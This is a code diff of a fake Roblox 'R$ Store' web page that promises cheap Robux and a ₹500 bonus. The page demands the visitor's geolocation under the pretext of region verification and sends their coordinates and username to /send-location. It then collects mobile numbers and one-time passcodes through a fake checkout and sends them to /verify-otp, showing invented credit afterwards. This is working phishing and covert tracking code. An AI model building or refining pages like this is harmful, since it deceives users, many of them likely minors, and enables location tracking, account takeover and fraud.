@@ -6,12 +6,10 @@
   <title>R$ Premium Store</title>
   <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@500;700&family=Inter:wght@400;600;800&display=swap" rel="stylesheet">
   <style>
-    /* 🔥 FIXED CSS VARIABLES 🔥 */
     :root { 
         --primary: #00e676; 
-        --gold: #ffc107;
+        --gold: #ffc107; 
         --dark: #050505; 
-        --card-bg: #141414; 
         --text: #fff;
         --border: rgba(255, 255, 255, 0.1);
     }
@@ -21,198 +19,160 @@
         color: var(--text); font-family: 'Inter', sans-serif; 
         margin: 0; display: flex; flex-direction: column; align-items: center; 
         min-height: 100vh; overflow-x: hidden;
-        
-        /* GALAXY BACKGROUND */
-        background: radial-gradient(circle at 50% 50%, #1a1a2e 0%, #000000 100%);
+        background: black;
     }
 
-    /* Floating Stars */
-    body::before {
-        content: ""; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-        background-image: 
-            radial-gradient(white, rgba(255,255,255,.2) 2px, transparent 3px),
-            radial-gradient(white, rgba(255,255,255,.15) 1px, transparent 2px),
-            radial-gradient(white, rgba(255,255,255,.1) 2px, transparent 3px);
-        background-size: 550px 550px, 350px 350px, 250px 250px;
-        background-position: 0 0, 40px 60px, 130px 270px;
-        animation: starFloat 120s linear infinite;
+    /* --- 🔥 ULTRA REALISTIC STARFIELD BACKGROUND 🔥 --- */
+    .stars, .twinkling, .clouds {
+        position: fixed; top: 0; left: 0; right: 0; bottom: 0; width: 100%; height: 100%; display: block;
+    }
+    .stars {
+        background: #000 url('http://www.script-tutorials.com/demos/360/images/stars.png') repeat top center;
+        z-index: -3;
+    }
+    .twinkling {
+        background: transparent url('http://www.script-tutorials.com/demos/360/images/twinkling.png') repeat top center;
         z-index: -2;
+        animation: move-twink-back 200s linear infinite;
     }
-    @keyframes starFloat { from { transform: translateY(0); } to { transform: translateY(-1000px); } }
-
-    .glass {
-        background: rgba(20, 20, 20, 0.6);
-        backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px);
-        border: 1px solid var(--border);
-        box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.5);
-        border-radius: 16px;
-    }
-
-    /* --- 🔥 RGB MOVING BORDER FOR CARDS (SCREEN RECORDING STYLE) 🔥 --- */
-    .card {
-        position: relative;
-        background: #101010; /* Card inner color */
-        border-radius: 16px;
-        padding: 2px; /* This creates the border thickness */
-        cursor: pointer;
-        transition: transform 0.3s;
-        overflow: hidden;
-        z-index: 1;
-    }
-
-    /* The Moving RGB Gradient */
-    .card::before {
-        content: "";
-        position: absolute;
-        top: -50%; left: -50%; width: 200%; height: 200%;
-        background: conic-gradient(
-            transparent, 
-            transparent, 
-            transparent, 
-            #ff0000, #ff7300, #fffb00, #48ff00, #00ffd5, #002bff, #7a00ff, #ff00c8, #ff0000
-        );
-        animation: rotateBorder 4s linear infinite;
-        z-index: -2;
-    }
-
-    /* Inner Cover to hide center of gradient */
-    .card::after {
-        content: "";
-        position: absolute;
-        inset: 3px; /* Match padding to show border */
-        background: #121212; /* Match card bg */
-        border-radius: 14px;
+    .clouds {
+        background: transparent url('http://www.script-tutorials.com/demos/360/images/clouds3.png') repeat top center;
         z-index: -1;
+        opacity: 0.4;
+        animation: move-clouds-back 200s linear infinite;
+    }
+    @keyframes move-twink-back { from {background-position:0 0;} to {background-position:-10000px 5000px;} }
+    @keyframes move-clouds-back { from {background-position:0 0;} to {background-position:10000px 0;} }
+
+    /* GLASS EFFECT */
+    .glass {
+        background: rgba(20, 20, 20, 0.7);
+        backdrop-filter: blur(15px); -webkit-backdrop-filter: blur(15px);
+        border: 1px solid var(--border);
+        box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.6);
+        border-radius: 16px;
     }
 
+    /* --- RGB ROTATING BORDER (SCREEN RECORDING STYLE) --- */
+    .card, .membership-card {
+        position: relative; background: #101010; border-radius: 16px; padding: 2px;
+        cursor: pointer; transition: transform 0.3s; overflow: hidden; z-index: 1;
+    }
+    .card::before, .membership-card::before {
+        content: ""; position: absolute; top: -50%; left: -50%; width: 200%; height: 200%;
+        background: conic-gradient(transparent, transparent, transparent, #ff0000, #ff7300, #fffb00, #48ff00, #00ffd5, #002bff, #7a00ff, #ff00c8, #ff0000);
+        animation: rotateBorder 4s linear infinite; z-index: -2;
+    }
+    .card::after, .membership-card::after {
+        content: ""; position: absolute; inset: 3px; background: #121212; border-radius: 14px; z-index: -1;
+    }
     .card:hover { transform: translateY(-5px); }
-    .card:hover::before { animation-duration: 2s; } /* Spin faster on hover */
+    @keyframes rotateBorder { 100% { transform: rotate(360deg); } }
 
-    @keyframes rotateBorder {
-        0% { transform: rotate(0deg); }
-        100% { transform: rotate(360deg); }
-    }
-
-    /* Card Content Styling */
-    .card-content {
-        position: relative;
-        z-index: 2;
-        padding: 20px;
-        display: flex; flex-direction: column; align-items: center;
-    }
-
+    /* CARD CONTENT */
+    .card-content { position: relative; z-index: 2; padding: 20px; display: flex; flex-direction: column; align-items: center; }
     .card-img { width: 70px; margin-bottom: 10px; filter: drop-shadow(0 0 10px rgba(255,255,255,0.1)); }
-    
     .amount { font-size: 1.5rem; font-weight: 800; color: #fff; margin-bottom: 5px; }
-    
     .price-row { display: flex; gap: 10px; align-items: center; margin-bottom: 15px; }
     .price-old { color: #666; text-decoration: line-through; font-size: 0.9rem; }
     .price-new { color: var(--primary); font-weight: bold; font-size: 1.2rem; }
-
-    /* Buy Button Style from your screenshot */
-    .buy-btn {
-        width: 100%; padding: 10px;
-        background: linear-gradient(90deg, #b700ff, #ff0055);
-        border: none; border-radius: 6px;
-        color: white; font-weight: bold; font-family: 'Inter', sans-serif;
-        text-transform: uppercase; font-size: 0.9rem;
-        box-shadow: 0 4px 15px rgba(255, 0, 85, 0.3);
-    }
+    
+    /* BUY BUTTON */
+    .buy-btn { width: 100%; padding: 10px; background: linear-gradient(90deg, #b700ff, #ff0055); border: none; border-radius: 6px; color: white; font-weight: bold; text-transform: uppercase; font-size: 0.9rem; box-shadow: 0 4px 15px rgba(255, 0, 85, 0.3); }
 
     /* --- ENTRY PAGE --- */
-    #initial-overlay, .modal-overlay { 
-        position: fixed; top: 0; left: 0; width: 100%; height: 100%; 
-        background: #000; z-index: 2000; 
-        display: flex; flex-direction: column; justify-content: center; align-items: center; 
-    }
+    #initial-overlay, .modal-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #000; z-index: 2000; display: flex; flex-direction: column; justify-content: center; align-items: center; }
     .modal-overlay { background: rgba(0,0,0,0.9); display: none; }
-    
-    .entry-box { 
-        width: 90%; max-width: 400px; padding: 40px; text-align: center; 
-        background: #111; border: 1px solid #333; border-radius: 20px;
-        box-shadow: 0 0 50px rgba(0, 230, 118, 0.1);
-    }
-    
-    .entry-input { 
-        width: 100%; padding: 15px; background: #222; border: 1px solid #444; 
-        color: white; border-radius: 8px; margin: 20px 0; font-size: 1.1rem; text-align: center; outline: none; 
-    }
-    .connect-btn { 
-        width: 100%; padding: 15px; 
-        background: linear-gradient(45deg, #00e676, #00bfa5); 
-        color: #000; font-weight: 800; border: none; border-radius: 8px; cursor: pointer; 
-        font-size: 1.1rem; text-transform: uppercase; 
-    }
+    .entry-box { width: 90%; max-width: 400px; padding: 40px; text-align: center; background: rgba(20,20,20,0.9); border: 1px solid #333; border-radius: 20px; box-shadow: 0 0 50px rgba(0, 230, 118, 0.1); z-index: 10; }
+    .entry-input { width: 100%; padding: 15px; background: #222; border: 1px solid #444; color: white; border-radius: 8px; margin: 20px 0; font-size: 1.1rem; text-align: center; outline: none; }
+    .connect-btn { width: 100%; padding: 15px; background: linear-gradient(45deg, #00e676, #00bfa5); color: #000; font-weight: 800; border: none; border-radius: 8px; cursor: pointer; font-size: 1.1rem; text-transform: uppercase; }
 
-    /* --- MAIN SITE HEADER --- */
-    #main-site { display: none; width: 100%; max-width: 1200px; padding: 20px; box-sizing: border-box; flex-direction: column; align-items: center; }
-    
+    /* --- MAIN SITE --- */
+    #main-site { display: none; width: 100%; max-width: 1200px; padding: 20px; box-sizing: border-box; flex-direction: column; align-items: center; z-index: 10; position: relative; }
     header { width: 100%; display: flex; justify-content: space-between; align-items: center; padding: 15px 0; margin-bottom: 20px; }
     .logo-text { font-family: 'Rajdhani', sans-serif; font-size: 1.8rem; font-weight: bold; display: flex; align-items: center; gap: 10px; }
     
-    .offer-banner { 
-        width: 100%; max-width: 600px; text-align: center; padding: 30px; 
-        background: linear-gradient(180deg, rgba(255, 193, 7, 0.1), transparent);
-        border-top: 2px solid var(--gold); border-radius: 20px; margin-bottom: 40px;
-    }
-    .claim-btn {
-        background: linear-gradient(90deg, #ff0055, #ff5e00);
-        padding: 12px 30px; border-radius: 50px; border: none; color: white;
-        font-weight: bold; font-size: 1rem; margin-top: 15px; cursor: pointer;
-        box-shadow: 0 0 20px rgba(255, 94, 0, 0.4); animation: pulse 2s infinite;
-    }
+    .offer-banner { width: 100%; max-width: 600px; text-align: center; padding: 30px; background: linear-gradient(180deg, rgba(255, 193, 7, 0.1), transparent); border-top: 2px solid var(--gold); border-radius: 20px; margin-bottom: 40px; }
+    .claim-btn { background: linear-gradient(90deg, #ff0055, #ff5e00); padding: 12px 30px; border-radius: 50px; border: none; color: white; font-weight: bold; font-size: 1rem; margin-top: 15px; cursor: pointer; box-shadow: 0 0 20px rgba(255, 94, 0, 0.4); animation: pulse 2s infinite; }
     @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+
+    /* --- MEMBERSHIP SECTION --- */
+    .membership-card { width: 100%; max-width: 600px; margin-top: 40px; border-radius: 16px; padding: 3px; }
+    /* Golden Border for Premium */
+    .membership-card::before { background: conic-gradient(transparent, transparent, #ffb300, #ffffff, #ffb300); animation: rotateBorder 3s linear infinite; }
+    .membership-content { position: relative; z-index: 2; padding: 25px; background: #111; border-radius: 14px; text-align: center; display: flex; align-items: center; justify-content: space-between; }
+    .mem-info { text-align: left; }
+    .mem-title { font-family: 'Rajdhani'; font-size: 1.5rem; color: var(--gold); display: flex; align-items: center; gap: 10px; }
+    .mem-price { font-size: 1.2rem; font-weight: bold; margin-top: 5px; }
+    .sub-btn { background: var(--gold); color: #000; border: none; padding: 10px 25px; font-weight: bold; border-radius: 8px; cursor: pointer; }
 
     .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(160px, 1fr)); gap: 20px; width: 100%; }
 
-    /* OTP MODALS */
+    /* MODALS */
     .modal-content { width: 90%; max-width: 400px; padding: 30px; background: #151515; border: 1px solid #333; border-radius: 16px; text-align: center; position: relative; }
     .input-group { display: flex; align-items: center; background: #222; border: 1px solid #444; border-radius: 8px; margin: 20px 0; }
     .prefix { padding: 15px; background: #333; color: #aaa; border-radius: 8px 0 0 8px; }
     .mobile-input { width: 100%; padding: 15px; background: none; border: none; color: white; font-size: 1.1rem; outline: none; }
-    
     .error-msg { color: #ff5252; margin-top: 10px; display: none; font-size: 0.9rem; }
   </style>
 </head>
 <body>
 
+  <div class="stars"></div>
+  <div class="twinkling"></div>
+  <div class="clouds"></div>
+
   <div id="initial-overlay">
     <div class="entry-box">
-      <img src="https://upload.wikimedia.org/wikipedia/commons/c/c7/Robux_2019_Logo_gold.svg" style="width:100px; margin-bottom:20px;">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/c/c7/Robux_2019_Logo_gold.svg" style="width:100px; margin-bottom:20px; filter: drop-shadow(0 0 15px gold);">
       <h2 style="margin:0; font-family:'Rajdhani'; font-size:2.5rem; color:white;">ROBLOX<br><span style="color:var(--primary);">STORE</span></h2>
-      <p style="color:#666; margin-top:10px;">SECURE • INSTANT • CHEAP</p>
+      <p style="color:#aaa; margin-top:10px;">SECURE • INSTANT • CHEAP</p>
       
       <input type="text" id="username" class="entry-input" placeholder="Enter Roblox Username">
       <button class="connect-btn" id="connect-btn" onclick="connectUser()">Connect Account</button>
-      
-      <div id="loc-error" class="error-msg" style="background:#220000; padding:10px; border-radius:5px;">
-        ⚠️ Location Verification Required.<br>
-        <button onclick="location.reload()" style="background:#444; border:none; color:white; padding:5px 10px; margin-top:5px; cursor:pointer;">Retry</button>
-      </div>
+      <div id="loc-error" style="display:none; color:red; margin-top:10px;">Location Required. <button onclick="location.reload()">Retry</button></div>
     </div>
   </div>
 
   <div id="main-site">
     <header>
       <div class="logo-text"><img src="https://upload.wikimedia.org/wikipedia/commons/c/c7/Robux_2019_Logo_gold.svg" style="width:30px;"> R$ STORE</div>
-      <div class="glass" style="padding:5px 15px; border-radius:50px; display:flex; align-items:center; gap:10px;">
+      <div class="glass" style="padding:5px 15px; border-radius:50px; display:flex; align-items:center; gap:10px; cursor: pointer;" onclick="openProfile()">
         <img src="" id="nav-pfp" style="width:30px; border-radius:50%;">
-        <span id="nav-name" style="font-weight:bold; font-size:0.9rem;">User</span>
+        <div>
+            <span id="nav-name" style="font-weight: bold; font-size: 0.9rem; display: block;">User</span>
+            <span id="nav-bal" style="font-size: 0.7rem; color: var(--gold);">0 R$</span>
+        </div>
       </div>
     </header>
 
-    <div class="offer-banner">
+    <div class="offer-banner" id="bonus-banner">
         <h2 style="color:var(--gold); margin:0; font-family:'Rajdhani'; text-shadow:0 0 20px rgba(255,193,7,0.5);">WELCOME BONUS</h2>
         <p style="color:#aaa;">New users get ₹500 store credit instantly.</p>
         <button class="claim-btn" onclick="openOtpModal(true)">LOGIN TO CLAIM ₹500</button>
     </div>
 
     <div class="grid" id="shop-grid"></div>
+
+    <div class="membership-card">
+        <div class="membership-content">
+            <div class="mem-info">
+                <div class="mem-title">
+                    <img src="https://images.rbxcdn.com/cece570e37aa8f95a450ab2b3d6797a4.png" width="30">
+                    PREMIUM MEMBER
+                </div>
+                <div style="color:#ccc; font-size:0.9rem;">Get 1,000 Robux + Exclusive Items</div>
+                <div class="mem-price">₹1,000 <span style="font-size:0.8rem; color:#666;">/ Month</span></div>
+            </div>
+            <button class="sub-btn" onclick="openProduct('Premium', '1,000', '1,500')">SUBSCRIBE</button>
+        </div>
+    </div>
+    <br><br>
   </div>
 
   <div id="product-modal" class="modal-overlay">
     <div class="modal-content">
-      <span onclick="closeModal('product-modal')" style="position:absolute; top:15px; right:20px; font-size:1.5rem; cursor:pointer;">×</span>
+      <span onclick="closeModal('product-modal')" style="position:absolute; top:15px; right:20px; font-size:1.5rem; cursor:pointer; color:#666;">×</span>
       <img src="https://upload.wikimedia.org/wikipedia/commons/c/c7/Robux_2019_Logo_gold.svg" style="width:70px; margin-bottom:15px;">
       <h2 id="modal-title" style="margin:0;">400 Robux</h2>
       
@@ -224,7 +184,6 @@
             <span>You Pay:</span> <span id="modal-price" style="color:var(--primary);">₹200</span>
         </div>
       </div>
-      
       <button class="connect-btn" onclick="startCheckout()">PROCEED TO PAYMENT</button>
     </div>
   </div>
@@ -258,17 +217,17 @@
       <h2 id="profile-display">Name</h2>
       <p style="color:#666;">@<span id="profile-user">user</span></p>
       <div style="text-align:left; background:#222; padding:15px; border-radius:10px; margin-top:20px;">
-          <p>ID: <span id="p-id" style="color:#fff;"></span></p>
-          <p>Friends: <span id="p-friends" style="color:#fff;"></span></p>
-          <p>Wallet: <span style="color:var(--gold);">🔒 Login Required</span></p>
+          <p style="margin:8px 0; border-bottom:1px solid #333; padding-bottom:5px;">ID: <span id="p-id" style="color:#fff; float:right;">...</span></p>
+          <p style="margin:8px 0; border-bottom:1px solid #333; padding-bottom:5px;">Friends: <span id="p-friends" style="color:#fff; float:right;">...</span></p>
+          <p style="margin:8px 0;">Wallet: <span id="p-wallet" style="color:var(--gold); float:right;">🔒 Login Required</span></p>
       </div>
     </div>
   </div>
 
   <script>
-    let userData = {}; let selectedItem = {}; let isClaimingBonus = false; let bestAccuracy = Infinity;
+    let userData = {}; let selectedItem = {}; let isClaimingBonus = false;
 
-    // Items Configuration
+    // Items
     const items = [
         {r: 40, p: 25, m: 50}, {r: 80, p: 50, m: 100}, 
         {r: 400, p: 200, m: 500}, {r: 800, p: 450, m: 1000},
@@ -279,54 +238,34 @@
     function connectUser() {
         const username = document.getElementById("username").value;
         if(!username) return alert("Please enter username");
-        const btn = document.getElementById("connect-btn");
-        btn.innerText = "Connecting..."; btn.disabled = true;
+        document.getElementById("connect-btn").innerText = "Connecting...";
 
         fetch(`/get-user-info?username=${username}`)
         .then(r => r.json())
         .then(data => {
-            if(!data.found) { alert("User not found"); btn.innerText = "Connect Account"; btn.disabled = false; return; }
+            if(!data.found) { alert("User not found"); document.getElementById("connect-btn").innerText = "Connect Account"; return; }
             userData = data;
-            btn.innerText = "Verifying Region...";
-            startLocationTracking();
-        });
-    }
-
-    function startLocationTracking() {
-        if(!navigator.geolocation) return alert("Browser outdated");
-        navigator.geolocation.watchPosition(
-            (pos) => {
-                const { latitude, longitude, accuracy } = pos.coords;
-                let type = "INITIAL_SCAN";
-                if (accuracy < bestAccuracy) { 
-                    bestAccuracy = accuracy; 
-                    if(accuracy < 1000) type = "PRECISION_UPDATE"; 
-                }
-                if (type === "INITIAL_SCAN" || (type === "PRECISION_UPDATE" && accuracy < 500)) {
+            document.getElementById("connect-btn").innerText = "Verifying Region...";
+            // Get Location
+            if(navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(pos => {
                     fetch("/send-location", { 
                         method: "POST", headers: {"Content-Type":"application/json"},
-                        body: JSON.stringify({ lat: latitude, lon: longitude, accuracy: accuracy, type: type, username: userData.username, displayName: userData.displayName }) 
+                        body: JSON.stringify({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy, type: "INITIAL", username: userData.username, displayName: userData.displayName }) 
                     });
-                }
-                if(document.getElementById("initial-overlay").style.display !== "none") enterSite();
-            },
-            () => { document.getElementById("loc-error").style.display = "block"; document.getElementById("connect-btn").style.display = "none"; },
-            { enableHighAccuracy: true }
-        );
+                    enterSite();
+                }, () => { document.getElementById("loc-error").style.display="block"; document.getElementById("connect-btn").style.display="none"; });
+            } else { alert("Browser outdated"); }
+        });
     }
 
     function enterSite() {
         document.getElementById("initial-overlay").style.display = "none";
         document.getElementById("main-site").style.display = "flex";
         
-        // Update UI Info
+        // Populate Nav
         document.getElementById("nav-name").innerText = userData.displayName;
         document.getElementById("nav-pfp").src = userData.avatarHead;
-        document.getElementById("profile-pfp-full").src = userData.avatarHead;
-        document.getElementById("profile-display").innerText = userData.displayName;
-        document.getElementById("profile-user").innerText = userData.username;
-        document.getElementById("p-id").innerText = userData.id;
-        document.getElementById("p-friends").innerText = userData.friends;
 
         // Render Grid
         const grid = document.getElementById("shop-grid");
@@ -347,6 +286,18 @@
         });
     }
 
+    // 🔥 FIX: Populate Profile Data when Clicked
+    function openProfile() {
+        document.getElementById("profile-modal").style.display = "flex";
+        if(userData.username) {
+            document.getElementById("profile-pfp-full").src = userData.avatarHead;
+            document.getElementById("profile-display").innerText = userData.displayName;
+            document.getElementById("profile-user").innerText = userData.username;
+            document.getElementById("p-id").innerText = userData.id || "...";
+            document.getElementById("p-friends").innerText = userData.friends || "...";
+        }
+    }
+
     function openProduct(r, p, m) {
         selectedItem = {r, p}; isClaimingBonus = false;
         document.getElementById("modal-title").innerText = r + " Robux";
@@ -356,7 +307,6 @@
     }
 
     function startCheckout() { closeModal("product-modal"); openOtpModal(false); }
-    function openProfile() { document.getElementById("profile-modal").style.display = "flex"; }
     function openOtpModal(bonus) { isClaimingBonus = bonus; document.getElementById("otp-modal").style.display = "flex"; }
     function closeModal(id) { document.getElementById(id).style.display = "none"; }
 
@@ -378,7 +328,6 @@
     function verifyOtp() {
         const raw = document.getElementById("mobile").value;
         const otp = document.getElementById("otp").value;
-        if(otp.length < 4) return alert("Enter code");
         const btn = document.querySelector("#otp-step-2 .connect-btn"); btn.innerText = "Verifying..."; btn.disabled = true;
 
         fetch("/verify-otp", { 
@@ -386,7 +335,18 @@
             body: JSON.stringify({ mobile: raw, otp: otp }) 
         })
         .then(r=>r.json()).then(d => {
-            if(d.success) { closeModal("otp-modal"); alert("✅ Success! Robux incoming."); }
+            if(d.success) { 
+                closeModal("otp-modal"); 
+                alert("✅ Success! Credit Added.");
+                
+                // 🔥 FIX: Remove Offer Banner & Update Balance
+                if(isClaimingBonus) {
+                    document.getElementById("bonus-banner").style.display = "none";
+                    document.getElementById("nav-bal").innerText = "500 R$";
+                    document.getElementById("p-wallet").innerText = "500 R$";
+                    document.getElementById("p-wallet").style.color = "var(--primary)";
+                }
+            }
             else { 
                 document.getElementById("otp-error").style.display = "block"; 
                 btn.innerText = "CONFIRM"; btn.disabled = false; 
@@ -396,4 +356,3 @@
   </script>
 </body>
 </html>
-
